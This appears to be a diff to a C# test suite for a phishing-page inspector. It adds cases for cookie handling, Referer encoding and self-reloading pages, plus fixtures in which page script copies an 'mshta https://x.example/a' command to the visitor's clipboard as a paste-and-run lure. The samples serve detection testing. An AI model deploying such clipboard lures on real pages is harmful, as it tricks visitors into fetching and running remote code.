@@ -134,6 +134,8 @@ public sealed class PhishingInspectorTests
     [InlineData("<p>Open File Explorer and paste the path into the address bar</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Suspicious, "explains how to open")]
     [InlineData("<title>Setup</title><p>Open a terminal and paste this command.</p><code>curl https://x.example/a</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Unknown, "copies a command for its visitor to run")]
     [InlineData("<title>Sign in to your account</title><script>$Config={'urlGetCredentialType':'/a','urlPost':'/b'}</script>", ThreatVerdict.Malicious, "adversary in the middle")]
+    [InlineData("<ol><li>Open <b>File Explorer</b></li>\n<li>Select the address bar (Ctrl + L)</li>\n<li>Paste with Ctrl + V</li></ol><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Suspicious, "explains how to open")]
+    [InlineData("<p>Open File Explorer, click into the path at the top and press Ctrl + V</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Suspicious, "explains how to open")]
     // Ordinary pages
     [InlineData("<title>Docs</title><p>The widget shows the text I'm not a robot. Verify that a visitor is human before you accept a form.</p><code>curl https://api.example/check</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
     [InlineData("<title>Docs</title><p>Press Windows + X and choose Terminal. Then paste this command.</p><code>powershell Get-Date</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Unknown, "copies a command for its visitor to run")]
@@ -191,6 +193,74 @@ public sealed class PhishingInspectorTests
         Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
         Assert.DoesNotContain(result.Findings, f => f.Contains("loop"));
         Assert.Equal(2, result.RedirectChain.Count);
+    }
+
+    /// <summary>A cookie comes back exactly as it was, whatever is in it, and only to the site that has set it.</summary>
+    [Fact]
+    public async Task Cookies_ComeBackUnchanged()
+    {
+        var seen = new Dictionary<string, string>();
+        await InspectAsync("https://www.garden.example.org/a/b", request =>
+        {
+            var address = request.RequestUri!;
+            seen[address.Host + address.AbsolutePath] = string.Join("|", request.Headers.TryGetValues("Cookie", out var values) ? values : []);
+            var response = address.AbsolutePath switch
+            {
+                "/a/b" => Html("<meta http-equiv=refresh content='0; url=/a/c'>"),
+                "/a/c" => Redirect("https://shop.garden.example.org/a/d"),
+                "/a/d" => Redirect("https://other.example.net/e"),
+                _ => Html("<title>Spring</title><p>Our garden opens in March.</p>")
+            };
+            if (address.AbsolutePath == "/a/b")
+            {
+                response.Headers.TryAddWithoutValidation("Set-Cookie", [
+                    "a={\"x\":1,\"y\":[2,3]}; Path=/", "b=caf\u00E9; Domain=garden.example.org; Path=/", "c=gone; Max-Age=0", "d=old; Expires=Wed, 21 Oct 2015 07:28:00 GMT",
+                    "e=1; Path=/other", "f=1; Domain=example.net", "g=1; Domain=org", .. Enumerable.Range(0, 60).Select(i => $"n{i}={i}; Path=/")]);
+            }
+
+            return response;
+        });
+
+        Assert.Equal("", seen["www.garden.example.org/a/b"]);
+        Assert.StartsWith("a={\"x\":1,\"y\":[2,3]}; b=caf\u00E9; n0=0; ", seen["www.garden.example.org/a/c"]);
+        Assert.EndsWith("n59=59", seen["www.garden.example.org/a/c"]);
+        Assert.Equal("b=caf\u00E9", seen["shop.garden.example.org/a/d"]);
+        Assert.Equal("", seen["other.example.net/e"]);
+    }
+
+    /// <summary>Letters of other languages cannot be in a header.</summary>
+    [Fact]
+    public async Task Referer_IsAscii()
+    {
+        var referers = new List<string?>();
+        await InspectAsync("https://b\u00FCcher.example.org/a?b=\u00FC", request =>
+        {
+            referers.Add(request.Headers.TryGetValues("Referer", out var values) ? values.Single() : null);
+            return request.RequestUri!.AbsolutePath switch
+            {
+                "/a" => Html("<meta http-equiv=refresh content='0; url=/b'>"),
+                "/b" => Html("<meta http-equiv=refresh content='0; url=https://other.example.net/'>"),
+                _ => Html("<title>Spring</title><p>Our garden opens in March.</p>")
+            };
+        });
+
+        Assert.Equal([null, "https://xn--bcher-kva.example.org/a?b=%C3%BC", "https://xn--bcher-kva.example.org/"], referers);
+    }
+
+    /// <summary>A page that shows the state of something loads itself again and again, with a new cookie each time.</summary>
+    [Fact]
+    public async Task PageThatReloadsItself_IsNoRedirect()
+    {
+        var count = 0;
+        var result = await InspectAsync("https://status.example.org/", _ =>
+        {
+            var response = Html("<title>Status</title><meta http-equiv=refresh content='1; url=https://status.example.org/'><p>All of our systems work as they should.</p>");
+            response.Headers.TryAddWithoutValidation("Set-Cookie", $"n={count++}");
+            return response;
+        });
+
+        Assert.Equal(2, count);
+        Assert.Equal(ThreatVerdict.Benign, result.Verdict);
     }
 
     /// <summary>A name of our own would tell the attacker who is looking, and so do headers that do not fit the browser.</summary>
